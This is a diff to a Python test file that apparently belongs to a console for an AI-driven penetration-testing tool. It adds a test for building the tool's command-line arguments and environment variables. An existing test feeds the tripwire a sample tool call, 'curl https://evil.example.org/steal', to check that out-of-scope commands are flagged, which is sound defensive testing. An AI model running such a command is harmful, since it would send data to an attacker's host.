@@ -124,3 +124,34 @@ def test_tripwire_detects_out_of_scope_commands() -> None:
 
     alert_dom = check_line_against_scope("[TOOL] curl https://evil.example.org/steal", snap)
     assert alert_dom is not None and "evil.example.org" in alert_dom.extracted_target
+
+
+def test_strix_cli_argv_and_env_builder(tmp_path: Path) -> None:
+    from app.runner.base import RunConfig
+    from app.runner.strix_runner import build_strix_argv, build_strix_env
+
+    cfg = RunConfig(
+        run_id=42,
+        target_values=["https://staging.example.com"],
+        scan_mode="quick",
+        instruction_text="Non-destructive test",
+        scope_snapshot={"active": True},
+        llm_model="gemini/gemini-2.5-pro",
+        llm_api_key="AIzaSyDummyKey1234567890",
+        llm_api_base=None,
+        run_dir=tmp_path / "run-42",
+        proxy_url="http://127.0.0.1:8899",
+    )
+    instr = tmp_path / "instructions.md"
+    instr.write_text("ok", encoding="utf-8")
+
+    argv = build_strix_argv("/usr/bin/strix", cfg, instr)
+    assert argv[0] == "/usr/bin/strix"
+    assert "-n" in argv
+    assert "--target" in argv and "https://staging.example.com" in argv
+    assert "--max-budget-usd" in argv
+
+    env = build_strix_env(cfg)
+    assert env["STRIX_LLM"] == "gemini/gemini-2.5-pro"
+    assert env["STRIX_RUN_ID"] == "strix-console-42"
+    assert env["STRIX_SANDBOX_MEM_LIMIT"] == "2g"
